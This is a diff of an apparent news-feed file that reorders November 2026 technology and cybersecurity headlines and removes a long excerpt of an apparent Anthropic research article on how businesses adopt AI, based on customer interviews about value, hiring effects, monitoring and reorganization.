 ### [Mercedes offering employees up to ₹4.2 crore to quit](https://news.google.com/rss/articles/CBMimwFBVV95cUxNN0dyc0JQWHIzdVVPb1JJUjlvTmNTaWxMUjZ6cjFaYnNqR0diUFNaZ3hVeGJWdmcwak91dVI1TTdsV0xxanpBM2xSVHJVd1NUS0VlS0xyVS1iSmJjZUNLVGpla2ZHaFdVdVp0RzItMWk1YlA5T0J0aDBHQjZJczFWT1JaRkJ6cVJQc3A1LURqOU4xTml4NDQ2SVpObw?oc=5)
 2026-11-30 · Google News: SonicWall · SonicWall
@@ -132725,7 +131342,7 @@ Register for the webinar.
 2026-11-25 · Google News: PwC · PwC
 
 ### [Migrating our Messages API to Rust](https://www.anthropic.com/research/migrating-api-to-rust)
-2026-11-25 · Anthropic Research
+2026-11-25 · Anthropic Engineering
 
 > This allowed us to ship an API on Rust that uses about 70% less CPU per request and cuts median time to first token by about 20% without ever taking the service offline or...
 
@@ -133881,11 +132498,11 @@ A long-term goal of programmable structure-based design is to let researchers sp
 
 Now, tools like Astra are helping amateur astronomers design and run searches of their own, often on data that has already yielded the more obvious exoplanet signals. Kevin Bond, an engineer at OpenAI, came to astronomy through his love of photographing the night sky. He used Codex to search observations of about 100,000 stars from the Kepler telescope, a planet-hunting mission that ran from 2009 to 2018. Ethan Byrd, founder of the email infrastructure start-up Primitive, has always loved astronomy. Working independently of Bond, he tried several AI models before choosing Astra to help him analyze telescope data from about 19 million stars.
 
-### [Which car is cheaper to own over 5 yrs, petrol or electric?](https://news.google.com/rss/articles/CBMipAFBVV95cUxPZWFwVlZuQTFEam1HLURFZEpfTGdla2k2UjM2eldSQkl6SUxJNXp2dFUxbEtXbWtPZEZfTnZKZl9uT3FIc1ZTdkZvRFJsRWI5UnF4a01tMTM0bzU5Tl9OX1RieS1lTlBLczJmOUNpdzZDTzc2ZzJCbXhOa3Q1dXhlS1R0ZlM3SVF4aWMyRkVKOVZxbXNrV1NvME9taG5wN2trX3I5SQ?oc=5)
-2026-11-24 · Google News: SonicWall · SonicWall
-
 ### [Zscaler CEO: CrowdStrike Deal Will ‘Change The Way Cyber Is Done’](https://news.google.com/rss/articles/CBMiowFBVV95cUxPRkppOHMxLVdvdWd0MXQwTGFZU3FQTzdDWHhQVEFXcjhzQ1luaTZ0b2l6ZGUwclNVclo4U1Z5alh1RmtCSUV3VUt3Rld2bE1wR3RudXo0VHRDMFZDSy1IX0puN1ZKVzVublVVc3Z6YnZVOHJ3QnEwRmlfc3d3WWhKRFpuMC1iakJXMnNfWU5QSkdmMkNkQkFoOWs5eW5xUnFVazFj?oc=5)
 2026-11-24 · Google News: WWT · CrowdStrike
+
+### [Which car is cheaper to own over 5 yrs, petrol or electric?](https://news.google.com/rss/articles/CBMipAFBVV95cUxPZWFwVlZuQTFEam1HLURFZEpfTGdla2k2UjM2eldSQkl6SUxJNXp2dFUxbEtXbWtPZEZfTnZKZl9uT3FIc1ZTdkZvRFJsRWI5UnF4a01tMTM0bzU5Tl9OX1RieS1lTlBLczJmOUNpdzZDTzc2ZzJCbXhOa3Q1dXhlS1R0ZlM3SVF4aWMyRkVKOVZxbXNrV1NvME9taG5wN2trX3I5SQ?oc=5)
+2026-11-24 · Google News: SonicWall · SonicWall
 
 ### [Accenture vs. Palo Alto Networks: Which Tech Stock Is a Better Buy for 2027?](https://news.google.com/rss/articles/CBMixAFBVV95cUxPLWNKZ2JleE1tUlZCcHlGYlZwMGNuaENKVVdMRDBKRXFkdDN3V2p0SjNNMFRxU2tuUkphRlZmWUJFbDg1UEhuTlVKNVhCXzRpYnd4VGtORzBBUjNQbEcxbVFvRTBSb2pHMXgta2hTeFBaVk1SeWRjekhZZFVBS3JsOEZYUk9rSGxUd2RYck5VVm5MN29tXzc3a0dTUXJyeFdWcGNud2RVa29Ram54WERVUHUxZXhZXzFKbXliUFJ3LV9NVDc4?oc=5)
 2026-11-24 · Google News: Accenture · Palo Alto Networks
@@ -135208,9 +133825,6 @@ Clone this repo and copy the skill folders into the appropriate directory for yo
 
 You can’t perform that action at this time.
 
-### [Cisco, OpenAI Launch Project to Safeguard Agentic AI](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m11/cisco-openai-launch-project-to-safeguard-agentic-ai.html?source=rss)
-2026-11-23 · Cisco Newsroom · Cisco Security
-
 ### [From One Textbook to Eight CCIEs](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m11/from-one-textbook-to-eight-ccies.html?source=rss)
 2026-11-23 · Cisco Newsroom · Cisco Security
 
@@ -135284,6 +133898,9 @@ Jason Maynard
 Defenders need more time to patch with the influx of patching hitting operations
 
 Discover how Cisco Live Protect, virtual patching, and Secure Workload help defenders reduce vulnerability exposure while buying time for critical patches.
+
+### [Cisco, OpenAI Launch Project to Safeguard Agentic AI](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m11/cisco-openai-launch-project-to-safeguard-agentic-ai.html?source=rss)
+2026-11-23 · Cisco Newsroom · Cisco Security
 
 ### [Win With Tinubu Storms Kogi East For Wards’ Engagement For Tinubu’s Re-election.](https://news.google.com/rss/articles/CBMioAFBVV95cUxOZDJvblJMTWNjTVp3ZlBfb0l1THN5dDNTR3hybFczNGJKYkxucDZMZ2FtdnA1WVh6OU91MHoxM2lidS0tb2FNNHIzdDV2MmwzUXRLZzZkRjV0VTJDenhUemZpLXhVa00tWkNvQ0JNMThBaG9mQnRZNlJCVjFhVEd3NWhEUjlqNF9IUGh4bTc5b3ZCZFdQTE8td1V3VVRIWXhQ?oc=5)
 2026-11-23 · Google News: WWT · WWT
@@ -135393,15 +134010,6 @@ Whitepaper
 
 Building an AI-Ready Security Strategy
 
-### [Old CVEs Never Die](https://news.google.com/rss/articles/CBMiakFVX3lxTE9qYy1JRXMxd0FOa2lyTlJoN1VLZnd4VWMzdTlnRjY2VW5CYi1JX25waFd4OXFUTDJTTE1yVUNfbWczOHIzaXdUc3FnOHZGZ3BsZVc5cGdmRW5yUUptTEhXaFFfZk91M1hGMlE?oc=5)
-2026-11-23 · Google News: SonicWall · SonicWall
-
-### [Flying for Thanksgiving? Travel tips and rights before you go](https://news.google.com/rss/articles/CBMihwFBVV95cUxQcDE3MVVzNDNYdDIxYXYtc3dIc21CSVY1b2JRWTRjbWt5NVJScnZHOXdQaWpjMVNLWDE1VW1zYncwT3RwcEtJbi03Y1ZCaG8xdUx1QV9mdzJOdDBZcDN4TnlSUUhhczREZ0JLdXltMGphNzBDRW9saXNjbklOajFZOUlLNnpQTDDSAYwBQVVfeXFMUE9ZaVRiOG5wX2J4VDJIdWJmeWM3RmlvUE9tQktwbHIyc0hteEhsMHRoYmI2Tnl6Um5yNlNKYVFBUjExcWhDcWVVRkRRMzNjRUpiQk1TdkRwbW1ISFRkN2ZhYTJNbkxOeFJKcjM1azU5NHhHcG9faXQ4Tk9OX1Z3dGdCMFMwZkdBd19GNE4?oc=5)
-2026-11-23 · Google News: SonicWall · SonicWall
-
-### [CrowdStrike-Zscaler Deal Is A ‘Defining Moment’ For Cybersecurity Market: Partners](https://news.google.com/rss/articles/CBMiugFBVV95cUxNUV90Y2hZMFVyMG9nLXcxSWRWY0xtMV9tTlFzd2NNSl9EQnk0TTgtQ3BvOG5zUDNTQ1NsNWgyUmdsRnRBUFI1VjlMMG9HZUVudHFNMmU1SFJ1SFN6R2xLQ2JTZW1rQmd5UHhkay1aREhENGdObXUxMGVOTFc5UEc1SEdodlZpdUJ5M2Rsc1FXTXJDUGtyT1F2anR3WHhmeDJGb0NYb29ad0hJQUNhUjdQTkpvVTF0WklwVEE?oc=5)
-2026-11-23 · Google News: WWT · CrowdStrike
-
 ### [Connected intelligence for in-house legal](https://openai.com/business/learn/connected-intelligence-for-in-house-legal)
 2026-11-23 · OpenAI Blog
 
@@ -135420,13 +134028,19 @@ Watch OpenAI’s Stacey Wang and Craig Bruney, Mary O’Carroll of LECG, and Coo
 
 Richpanel designs the frontline agent to handle hundreds of thousands of conversations, making the cost of each interaction an important part of model selection. It uses GPT‑6 Luna and other OpenAI models for that work. Amit says Richpanel takes the same approach to its copilot and quality-assurance agents.
 
+### [CrowdStrike-Zscaler Deal Is A ‘Defining Moment’ For Cybersecurity Market: Partners](https://news.google.com/rss/articles/CBMiugFBVV95cUxNUV90Y2hZMFVyMG9nLXcxSWRWY0xtMV9tTlFzd2NNSl9EQnk0TTgtQ3BvOG5zUDNTQ1NsNWgyUmdsRnRBUFI1VjlMMG9HZUVudHFNMmU1SFJ1SFN6R2xLQ2JTZW1rQmd5UHhkay1aREhENGdObXUxMGVOTFc5UEc1SEdodlZpdUJ5M2Rsc1FXTXJDUGtyT1F2anR3WHhmeDJGb0NYb29ad0hJQUNhUjdQTkpvVTF0WklwVEE?oc=5)
+2026-11-23 · Google News: WWT · CrowdStrike
+
+### [Old CVEs Never Die](https://news.google.com/rss/articles/CBMiakFVX3lxTE9qYy1JRXMxd0FOa2lyTlJoN1VLZnd4VWMzdTlnRjY2VW5CYi1JX25waFd4OXFUTDJTTE1yVUNfbWczOHIzaXdUc3FnOHZGZ3BsZVc5cGdmRW5yUUptTEhXaFFfZk91M1hGMlE?oc=5)
+2026-11-23 · Google News: SonicWall · SonicWall
+
+### [Flying for Thanksgiving? Travel tips and rights before you go](https://news.google.com/rss/articles/CBMihwFBVV95cUxQcDE3MVVzNDNYdDIxYXYtc3dIc21CSVY1b2JRWTRjbWt5NVJScnZHOXdQaWpjMVNLWDE1VW1zYncwT3RwcEtJbi03Y1ZCaG8xdUx1QV9mdzJOdDBZcDN4TnlSUUhhczREZ0JLdXltMGphNzBDRW9saXNjbklOajFZOUlLNnpQTDDSAYwBQVVfeXFMUE9ZaVRiOG5wX2J4VDJIdWJmeWM3RmlvUE9tQktwbHIyc0hteEhsMHRoYmI2Tnl6Um5yNlNKYVFBUjExcWhDcWVVRkRRMzNjRUpiQk1TdkRwbW1ISFRkN2ZhYTJNbkxOeFJKcjM1azU5NHhHcG9faXQ4Tk9OX1Z3dGdCMFMwZkdBd19GNE4?oc=5)
+2026-11-23 · Google News: SonicWall · SonicWall
+
 ### [Booz Allen Hamilton beats out three to win $234M Navy PMW 120 Professional Support Services task](https://news.google.com/rss/articles/CBMivAFBVV95cUxNanpjOUo1VXoyTVVKSm4tOVNiU2RjUFNSd1MyMTBHbXNJNE9IeGRYOHFsY3oxT09wbmhYNm9fX2J5WUNpSTBBMmRucmRrOXFuYTRyTHFsaThKbUM4cmlwd0lwZEtWTHprYm9nWWNKQXp0cWo3bHN3NEJva3Jnd1diOFJxQzZac3IwZ3JjSDhXT3l5dHkzQ3dlc0JqTlpTSzFldDFjbVlRSUk1VVVXNnVuTEtfYVltOUt5RGxHVg?oc=5)
 2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [Booz Allen Exec Steve Escaravage Wins Fifth Wash100 Award](https://news.google.com/rss/articles/CBMiZEFVX3lxTFBFcmNZajJKSGhoaVJ2Qi01eF84bVpBaWhPZnVXNmc5LTJBaDJkVWNFenRyNGZ3UTJ0NWhoNURndHFkb2lJU3JhUUJidHVsb08wYm9HRVpEbkdaSU5XeHotX285TzA?oc=5)
-2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-
-### ['Overwhelming' support leads Trump to lock in Davies for national cyber czar](https://news.google.com/rss/articles/CBMijgFBVV95cUxONUVDWHduX1FTZ09ZdU1TRFJnR2xaOHhuLS02a3Zjal84SmhRQXdUOVhLYnVBRktnWXJYeEJFT3NINTFjVkdqLWVfeTZLZGJ6ZVlqMUNfdTVONmd5MlI3NkNFS3R6dXFjVkxMRDJHSWk5NDZNUEdjZDRMbHoySDN3WU9vbERVT1FBQkV6YmJn?oc=5)
 2026-11-23 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [Why Resilience Has to Come First](https://www.huntress.com/blog/why-resilience-has-to-come-first)
@@ -135506,183 +134120,6 @@ Protect the people, secure the system.
 Show notes
 
 Risky Bulletin: Security products start moving out of the Windows kernel
-
-### [Working with AI](https://www.anthropic.com/research/working-with-ai)
-2026-11-23 · Anthropic Research
-
-> We found: Sources of AI value
-
-Nathan Wilmers, Maxim Massenkoff, Peter McCrory
-
-Summary
-
-How are businesses across the economy adopting AI? What bottlenecks and challenges have they faced? How can employers reorganize human expertise around increasingly capable models? To understand businesses’ experiences better, we conducted 66 interviews with 58 of Anthropic’s enterprise customers. We found:
-
-Sources of AI value. Companies are deploying AI across a dizzying range of knowledge work tasks. In particular, they are increasingly using coding agents to bring software capabilities to nontechnical roles. Interviewees report that most uses of AI add value by increasing their output, rather than by cutting costs. They attribute this both to AI accelerating existing work and to its role in introducing novel product and service improvements.
-
-Impact on employment. Across our interviews, we saw very few examples of domestic layoffs that were driven by AI automation. Although some companies reported hiring more due to AI, most companies reported hiring less due to AI. Many also reported reducing their use of contractors, particularly offshore ones. These reported cuts could be an early warning of job disruption in the international business services industry.
-
-Bottlenecks. Companies reported a range of bottlenecks, including experts resisting AI deployment and tasks that are not accelerated by AI. As coding speeds up, for example, other tasks—like code review, sales, and strategic decision-making—increasingly need to keep pace.
-
-Limits to top-down and bottom-up approaches. Many companies approach AI by identifying a workflow to automate and rolling out a top-down solution. This approach can lead to job insecurity, fears of workplace surveillance, and resistance from the experts needed to set up an effective and durable workflow. Companies that distribute AI tools and wait for bottom-up adoption see some valuable AI use but face bottlenecks from unequal adoption and single-task AI implementations.
-
-Reorganizing for AI. Interviewees described the highest-value uses as involving meaningful reorganization. Some companies are broadening their employees’ roles to ensure individuals can take ownership over whole workflows, and are redeploying employees to the “bottleneck” tasks that AI models cannot do. Some also seek to empower employees by building out infrastructure to support nondeveloper coding and by providing broad-based internal access to business data. These companies are reorganizing to take advantage of ongoing model capability improvements rather than settling on a fixed approach that assumes AI tools will remain as powerful as they are today.
-
-Introduction
-
-The use of LLMs has exploded across the economy. How are human organizations reshaping around these strange new collaborators? Consider an employee at a midsize law firm that we spoke to. For years, the firm’s mailroom had followed the same protocol: a scanner sent PDFs of incoming correspondence to an inbox; a mail clerk opened each PDF, skimmed it, clicked “Save As,” renamed it, and placed it in the firm’s file system. The process took five minutes per letter. One day, a senior developer visited the mailroom to watch the mail being processed. In a month, he built an AI system that eventually became two API calls, which name the document based on its first page and then assign it a place in the firm’s document system. The mail clerks “were blown away.”
-
-An employee at another law firm we interviewed hoped AI would create “a second brain” for the firm. (“For higher-level stuff, it just opens up possibilities.”) But the firm struggled to get everyone to use AI effectively. Demand letters to potential defendants were filled with excessive em dashes and occasional errors. Attorneys building apps kept “running into the wall based on hallucinated menus or buttons that don’t exist.” Others worried about confidentiality and data security, or they just didn’t “have time to get onto this AI train.” A few power users inundated the firm with AI prose, “casually sending Claude-prompted seven-page instructions to the IT team.”
-
-A third law firm we spoke to adopted AI early and achieved strong uptake. One of the firm’s early projects was an AI timekeeping system that saved attorneys work tracking billable hours. IT staff saw parts of their job automated, but they then focused on building secure infrastructure to host apps and manage context that served the rest of the firm. As AI tools spread, the firm realized that associates were no longer needed to write first drafts of certain legal documents. But without writing, “how does an associate know if that’s a good draft or a bad draft?” So it introduced a new workflow where junior lawyers were “required to really take that first [AI-written] draft and work with a senior attorney,” pairing off and marking up and editing the draft together.
-
-These three firms applied the same technology in the same industry but in different ways. The first firm automated a workflow, creating efficiency gains but risking job displacement for the mail clerks. For the second, bottlenecks to adoption and effective implementation prevented job displacement but also blunted productivity gains that would benefit the firm. The third reorganized work without eliminating any jobs, because effective use of the technology required redeploying employees toward new tasks. The firm redesigned roles to maintain human expertise as a complement to increasingly capable AI models.
-
-In this article, we explore the connections between AI-driven value and work reorganization through 66 face-to-face interviews conducted across 58 companies in the US, all of which are in the midst of adopting AI. We interviewed executives, managers, and individual contributors. We talked to employees at AI-native startups and 100-year-old businesses. We interviewed people at manufacturers and tech companies. We spoke with structural engineers, dentists, and accountants; employees at hedge funds, law firms, and private equity firms; a property manager, a trucking company, and a publisher. They’re all Anthropic customers, but many also use other AI tools. They were selected for this study because of their range across industry, size, and AI usage, though they are not a random or systematically representative sample.
-
-As in other qualitative research, we present stories and a framework to organize them, with the expectation that follow-up quantitative research can test these ideas further. The interviews were done anonymously, both for the interviewees and their companies. Any names in the report are pseudonyms.
-
-How are businesses adapting to AI?
-
-In our interviews, we gained insight into how AI has become embedded in businesses across the economy. Some of the AI agents we heard about are sending faxes back and forth, as doctors’ offices refer and intake patients. Other agents are giving advice to technicians when an X-ray machine breaks, and still others are then marking up the X-rays to help patients better understand them. Agents are reading property deeds from the 1800s and working out delivery routes for gaming machines. Recently, an AI agent analyzed a company’s organizational chart and suggested departments where the company could add headcount: “Three heads here, we need to add two there, zero here.”
-
-Mostly, agents are writing code. Interviewees described 100 pieces of software that they wrote with AI in enough detail that we could categorize them. Eighty percent of this software automated previously manual work, like spreadsheet-based financial updates or taking meeting notes. Another 20% replaced existing software, often previously purchased from outside vendors. Agents are building apps for private parking enforcement, 401(k) audits, and trademark checks for new product names. They are making dashboards to track portfolio companies, equipment repairs, and debt collectors’ phone calls.
-
-How have human organizations harnessed these new assistants? We use our interviews to explore several aspects of these deployments. We begin by estimating how much value interviewees ascribe to AI deployments and relate that to a measure of how much organizational change they required to implement. Figure 1 plots nearly 300 AI applications that interviewees discussed in detail. We define an application as a specific AI use case in a specific company. We coded discussions of each application according to the value interviewees attributed to it and the extent to which the organization had to make significant organizational changes to accommodate it. These value assessments are primarily qualitative descriptions on the part of interviewees, not typically based on A/B tests or other quantitative assessments.1
-
-Figure 1 shows that many light-touch AI applications can fit into an existing organizational structure, like ad hoc data analysis or slide deck design. However, many of the simplest applications were rated as relatively low value by the employees who described them. Higher-value deployments tend to require changes to processes, like AI review of every code commit, or roles, like a marketing manager who edits skill.mds containing branding guidelines instead of designing individual documents.
-
-Several interviewees described AI adoption as essentially a challenge of organizational change: flattening organizations, shifting reporting lines, or dropping functions. At one firm, for example, executives decided that junior analysts were no longer necessary because executives could complete their own SQL queries. As one accountant put it, “It’s a combination of process re-engineering and systematic discipline.”
-
-There are several reasons why the most valuable applications led to significant organizational change. In some cases, the AI applications required a structural change in order to be successful, such as when a policy had to be clarified so that AI agents could rigorously apply it in an assessment workflow. In other cases, initial success spurred excitement about making larger organizational changes to further harness AI. In others, the success of using AI forced downstream changes. One commercial real estate company saw its staff start sending out client-facing documents themselves. But this meant they had violated company rules that asked employees to route external materials through the marketing department. As an IT director explained, “That’s good because, hey, we got another client. That’s bad because our standard operating procedures are starting to fall apart.” These stories echo academic research that shows that organizational change is necessary to derive value from transformative technologies.
-
-Next, we studied what, exactly, value means in the context of AI adoption. Figure 2 shows that interviewees described most AI applications as adding value by increasing a firm’s output rather than cutting costs. Around half of the applications that increased output were due to AI accelerating or expanding existing work. The other half were the result of AI improving the quality of products and services or creating new products altogether. For instance, a medical group improved service quality by using AI to give patients an up-front estimate of after-insurance costs. A commercial real estate manager mocked up vacant units for potential tenants with their own branding (“Here’s what your sandwich place would look like in this space”). A dental company introduced an after-hours AI answering service, so patients’ midnight calls no longer went to voicemail.
-
-In one-tenth of the use cases laid out in Figure 2, value was captured directly by employees, who were either doing more enjoyable work or were doing less work altogether. One manager described how bringing AI into his construction company meant that “work can be a joy again instead of a difficult, painful thing.” Senior engineers at an engineering consultancy described being thrilled to be free of tedious standards reconciliation work.
-
-This sentiment was particularly common in cases where AI sped up peripheral tasks that were distracting to experts, like making pitch decks for product developers or preparing CRM reports for sales representatives. An employee at one construction materials company said they appreciated a whole series of small, personal automations that were “changing my life because now I do so much less work.” An executive at a food industry company remarked on “the number of people who just have thanked me because they could take a vacation.” (This is consistent with a Danish survey that found that around 10% of employees who save time with AI chatbots say they take more breaks or have more leisure time.) But some managers were less enthused. One frustrated executive described his employees as hiding their AI-enabled successes, saying, “They don’t want you to know, because they want to use those 10 hours a week to go walk their dog.” A private equity manager suspected that, among workers at companies in his portfolio, “some of them are working basically half days.”
-
-Our interviews show substantial variation in the degree and kind of value companies derive from AI. The highest-value applications involve wide-reaching organizational change. These patterns warrant attention to the specifics of AI deployments across these companies. In the following section, we assess three common adoption strategies that we observed in our interviews: top-down automation, bottom-up experimentation, and a broader reorganization around AI.
-
-Top-down automation
-
-Mark racked his brain: had he messed anything up recently? As a paralegal at his law firm, he was rarely called into a partner’s office and even more rarely ended up in an office with two of the firm’s equity partners. They wanted to “talk about his AI use,” a topic that filled him with dread. He had already realized that models’ continued improvement would mean “the beginning of the end for my work.” He worried, “Why would anyone want to employ someone like me?”
-
-Mark’s fears were understandable—and far from unique. This past year, AI has loomed especially large in performance assessments across industries. Some of the most sobering moments in our interviews were when managers described making difficult decisions to terminate employees who wouldn’t adopt AI. One engineering leader described experiencing a “morale hit” after the company terminated a developer who, they said, “just kind of shut down instead of trying to embrace it.” As one person at a financial services firm said of their company’s AI push, “You either get on board or don’t. And this might not be the place for you [if you don’t].” An engineering executive described grappling with the massive performance differences he saw emerging between AI users and AI resisters. Ultimately, he said, “we had a couple people who started off extremely anti-AI, and they moved a little along the spectrum, but not enough, and so we ended up letting them go.” But even heavy AI users were not immune to fears of losing their jobs or falling behind: one operations manager said she woke at 3 a.m., fearing for her career, and asked Claude, “How do I make sure I set myself apart so that AI can’t do everything that I do?”
-
-These cases were rare. Overall, people at five companies described pushing out employees who would not adopt AI, and only two had seen AI automation fully eliminate a position and lead to someone losing their job. (By contrast, 10 companies reported hiring more due to AI, primarily into AI implementation roles and to bolster IT support, and others had grown rapidly for a variety of business reasons.) But layoffs weren’t the only adverse employment effect. People at two-thirds of the companies we spoke to reported reduced hiring due to AI: as one person put it, “We may not be firing, but we’re not hiring.” A third of these hiring declines were due to companies actively shrinking functions through attrition without backfilling the roles. But most were the result of companies forgoing hiring that, in the absence of AI, they would have needed to scale their businesses—a finding consistent with past work suggesting that AI-native startups employ fewer workers. As an engineering leader at a health management company put it, “We’ve added a lot of capacity by buying tokens instead of hiring people.”
-
-Beyond terminations and reduced hiring, nine companies described cutting contracted software developers, customer service representatives, legal counsel, and a range of back-office functions, many of which they had already offshored. These outsourced jobs, which are based on modular tasks (self-contained pieces of work that can be handed off separately), sometimes without high expectations for quality, have been particularly vulnerable to replacement. An executive at a company that worked with an offshore design firm said, “We’ve since fired them because now we can get better quality things faster and cheaper” with AI. A finance company downsized well over 100 offshore data and developer contractors. An operations leader at a software company explained that with AI-driven contract reviews, their “legal bill has just completely disappeared.”
-
-These reductions were often the result of top-down workflow automation. For example, one financial technology company adopted AI customer service agents and cut its offshore customer service contracts. Instead of managing human customer service representatives and fielding escalated calls themselves, customer service managers now review transcripts of conversations with the AI agents and edit the agents’ prompts, knowledge graphs, and general operating procedures. One company built an agent as part of a document review workflow. The agent reads submissions against the company’s approval policies and passes a structured analysis to human reviewers. Deploying the agent led the company to cut the number of reviewers it expected to hire for the coming year by more than 90%.
-
-These agentic automations—in which AI agents are given instructions and then operate largely autonomously—are more advanced than the chatbots that still define many employees’ experiences with AI. AI-native startups take these automated workflows to the extreme, both in the products they offer and in how they organize their own work. One Chief Operating Officer walked us through his one-stop agentic portal for operations, noting that 90% of his operations budget was spent on AI tokens and 10% on headcount. He said of his approach, “Look, don’t hire anybody on the back office. I’m going to automate it.”
-
-One AI startup founder told us bluntly that their company’s pitch was to replace the back-office workers their customers currently employed: “You’re trying to fire your [data] labelers, I guess.” A founder of a marketing startup described how their “marketing factory” had flipped from humans doing 80% of the work and AI doing 20% to the opposite. Another startup founder estimated that their company spent as much on internal AI use as on labor, and that it would need three times as many employees without AI. Overall, the six startups that gave us an estimate said they would need, on average, four times as many employees without AI.
-
-Another top-down deployment involves using AI to monitor employees more closely. Under the Anthropic Usage Policy, employee monitoring and its scope must be disclosed to employees, and the monitoring must be limited to employers’ systems for security, safety, logistics, or compliance purposes. The policy further defines employment decisions, like evaluating an employee’s performance, as high-risk, and requires a human in the loop and disclosure to employees. The workplace monitoring we heard about appeared to be compliant with these restrictions, and did not always involve Claude.
-
-One engineering executive explained, “You want to make your work legible to your manager. But nowadays I think you want to make your work legible to the agents your manager uses.” This executive, and others we spoke to, were ambivalent about the implications of these capabilities, seeing both the benefits of more accurate performance feedback and the risks of workplace surveillance—a “panopticon effect,” as one executive put it. An operations supervisor said he started each day by reviewing an AI report on the throughput and error rate of each member of his 12-person document extraction team: “If somehow there was a lag, then I can question back to them, ‘Okay, what happened this hour?’” Another operations director set up an AI-based assessment process for the firm’s customer service representatives. An agent codes their transcripts according to dozens of performance dimensions, then routes the results to a dashboard monitored by the customer service representatives’ managers.
-
-Top-down deployments like these shift power from employees to executives and owners. But they can also be brittle, because they can quickly become out of date or obsolete. For example, the dozens of performance dimensions that customer service representatives were rated on are scored by a two-year-old model and are not taken seriously by managers. Similarly, a law firm built a series of automations for document management but ended up with a number of low-quality “zombie” apps that were hardly used. One engineering leader described a chatbot their company had built for customer service workers—an early experiment built on an open-source chat interface—as “super basic; just chat and answer.” They said the system was difficult to update and maintain, and that “we haven’t spent any more time or money on it.”
-
-These systems are largely built by outside vendors rather than developed directly by internal users, and are marketed as targeted solutions for a specific industry and function. In interview after interview, companies described how improvements in model capabilities rendered these products outdated. As one employee said of one such system, “It’ll be obsolete in three months.” One executive despaired of the up-front investments needed to build top-down workflows as models rapidly improved: “It’s almost like we’re trying to throw darts at a spinning dart board.”
-
-Similar problems emerge in even the most ambitious automation attempts, those targeting knowledge work that requires deep expertise. Standing up effective workflows in these areas typically requires experts to design the agents’ prompts and evaluate their outputs. But this means experts are effectively being asked to build and maintain the very systems that could replace them. One software engineer, who we’ll call Ellen, described her first encounter with automated coding: “I don’t think that my job is secure… software engineers are going to be obsolete.” Another employee put it even more bluntly: “If I’m open to this, I’m essentially building my own coffin.”
-
-Managers also end up facing understandable resistance from employees. Recall the company that used AI to automate an approval workflow. It intended to double the output of expert reviewers and reduce hiring by more than 90%. The human reviewers balked. As one executive put it, “Just because [a reviewer] can now do double the amount of cases, how do you incentivize them to do double the amount of cases?” The company considered offering gift cards to get reviewers to comply. At the time of our interview, the executive noted that while some reviewers were down to two minutes of review per submission, “there’s some that are hanging out in the 10-plus minutes.”
-
-Likewise, recall the senior developer who’d automated one law firm’s mailroom. Fresh off that success, he told us, his COO put him on a more ambitious project: using AI to check for conflicts of interest among the firm’s prospective clients. Under the existing process, conflict staff would run a search, print out any hits, and pass “the buck right onto the attorney.” In under a week, he built a workflow that let attorneys request a check from an AI agent in plain language, which then routed the request through conflict-checking software. But the new workflow left it to the conflict staff to work through each potential conflict—and would often surface the types of complex and difficult conflicts that had previously been passed to the attorneys. Faced with this new work, the staff pushed back, the agent was shelved, and the firm returned to its old process.
-
-Top-down AI deployment is already changing hiring and contracting patterns by automating whole workflows. It is also prompting resistance from experts and raising fears of workplace surveillance. That resistance can result in abandoned or fragile automations.
-
-Bottom-up experimentation
-
-For many companies, the problems of layoffs or the AI panopticon haven’t really arrived. Recall Mark, the paralegal who worried for his job after being called in to meet his bosses. The meeting was not the one he expected. Mark explained to us that at the meeting, the partners noted that his demand letters were better than others’ and asked him how he'd prompted AI so effectively. Mark said he’d felt hesitant about sharing his workflows. He remembered telling them, “That’s my secret sauce. I have my own workflow, my own process, and respectfully—please, do not take this the wrong way—I do not want to share with anyone.”
-
-This pattern, of a few individual contributors thriving with AI, came up in many of our interviews, particularly for companies doing bottom-up deployments. Nontechnical knowledge workers with substantial expertise in a given domain often derived the highest value from such deployments. This is in line with prior research on Claude Code usage, which found that nontechnical experts had the highest task success rates. One accountant described “vibe-coding” an app that audits whether the 401(k) payments employers process actually end up in the investment fund they are intended for. This audit process requires matching payment records across dozens of different systems and providers and previously took accountants 80 hours. “I was able to show that to our team. They were like, ‘Wow, this is super cool,’” the accountant said. “They looked at me and they were like, ‘You built this?’ And I was like, ‘Sort of. I told Claude what I needed to do.’”
-
-In these cases, coding tools clearly empower domain experts. A former airport operations manager told us about building a vehicle tracking app, saying, “I was wielding AI like Excalibur.” Quality assurance supervisors at a chemical plant built an app to monitor filtration rates despite having no coding experience: “They know they’re using Python because [Claude] told them.”
-
-However, even the most dramatic success stories were often limited to changes that could be made from the bottom up. An employee at a manufacturing company explained, “We’re getting just these pockets of really cool stuff that could be great for our organization, but not necessarily a way to enable everyone to use that.” Swapping out a single software tool or building a new personal productivity app can be done by ambitious individual contributors. One investment manager at a real estate firm developed a deal tracker that replaced a third-party product that cost $10,000 per year. Another created a legacy Windows XP app that would have cost $250,000 to replace.
-
-While many of these homegrown software replacements seem like notable upgrades at first, they still require review and ongoing maintenance—which means they can result in relatively small savings overall. How customized (and, therefore, how complex) does a deal tracker really need to be? An operations director at a large law firm considered building out dashboards to monitor their recruitment pipeline, but realized:
-
-That’s small beans. There are plenty of SaaS [products] out there that can help you make dashboards. What is it—$30 a month, $50 a month, $100 a month, even? So, we can save that money by vibe coding. But the maintenance cost obviously goes up as well, and we have to get our talent manager to start maintaining a vibe-coded dashboard.
-
-Likewise, an engineer at a government services firm considered using AI to customize their software but decided that even if it helped them win a few contracts, “we don’t think it’s super sustainable from the maintenance and support side still. It just requires a lot of staffing.”
-
-Figure 3 summarizes the 140 pieces of software that interviewees described as being built with AI, broken down by the software’s purpose and the role of the person who worked with AI to build it. It shows that product features and technical infrastructure remain solidly within the purview of technical employees, while nontechnical employees focus on internal apps and dashboards. This implies that the bulk of software built by nondevelopers still requires support or infrastructure from technical employees.
-
